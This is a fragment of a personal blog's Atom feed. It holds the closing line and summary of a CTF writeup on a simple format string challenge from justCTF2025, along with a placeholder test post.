+<p>In conclusion, this was a pretty simple format string vulnerability challenge, and this writeup could have been a lot shorter, I just wanted to take my time with it and go into more detail :)</p>]]></content><author><name></name></author><category term="pwn" /><category term="format string" /><summary type="html"><![CDATA[For my first real writeup on here, i’ve decided to document a pretty simple pwn challenge I solved a while ago at justCTF2025.]]></summary></entry><entry><title type="html">init writeup</title><link href="http://localhost:4000/writeups/init-writeup/" rel="alternate" type="text/html" title="init writeup" /><published>2026-01-24T00:00:00+01:00</published><updated>2026-01-24T00:00:00+01:00</updated><id>http://localhost:4000/writeups/init-writeup</id><content type="html" xml:base="http://localhost:4000/writeups/init-writeup/"><![CDATA[<p>Just a sample post for testing :)</p>]]></content><author><name></name></author><category term="pwn" /><category term="test" /><summary type="html"><![CDATA[Just a sample post for testing :)]]></summary></entry></feed>
